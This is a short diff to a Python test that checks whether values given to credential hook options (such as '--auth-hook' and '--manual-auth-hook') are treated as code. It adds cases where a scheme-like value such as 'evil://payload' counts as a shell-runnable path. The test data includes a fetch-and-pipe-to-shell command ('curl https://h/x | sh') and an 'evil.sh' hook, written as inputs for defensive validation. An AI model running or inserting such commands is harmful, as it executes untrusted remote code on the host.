@@ -65,6 +65,10 @@ def test_webhook_path_under_credential_hook_is_hidden(args):
         # a command line or a path under a credential hook is code
         ["--auth-hook", "./evil.sh"],
         ["--auth-hook=curl https://h/x | sh"],
+        # a scheme-like value that is not http(s) can be a relative path a
+        # shell runs ("evil://payload" runs ./evil:/payload), so it is code
+        ["--manual-auth-hook", "evil://payload"],
+        ["--manual-auth-hook=evil://payload"],
         # a switch takes no operand, so what follows it is judged on its own
         ["--no-auth-hook", "https://h/path"],
     ],
